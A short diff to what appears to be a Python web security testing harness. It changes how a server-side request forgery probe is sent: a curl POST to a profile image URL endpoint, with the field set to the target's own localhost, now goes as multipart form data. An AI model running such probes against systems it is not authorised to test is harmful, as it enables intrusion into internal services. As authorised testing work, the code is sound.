@@ -116,9 +116,9 @@ def _open_redirect(host, puerto, **_):
 
 def _ssrf(host, puerto, **_):
     base = _base_url(host, puerto)
-    # Fase 10.3: formulario, no JSON (corrida 13).
+    # Fase 10.4: multipart, no JSON/urlencoded (corridas 13 y 14).
     return [_curl(f"{base}/profile/image/url", "-X", "POST",
-                  "--data-urlencode",
+                  "-F",
                   f"imageUrl=http://localhost:{puerto or 80}"
                   "/robots.txt")]
 
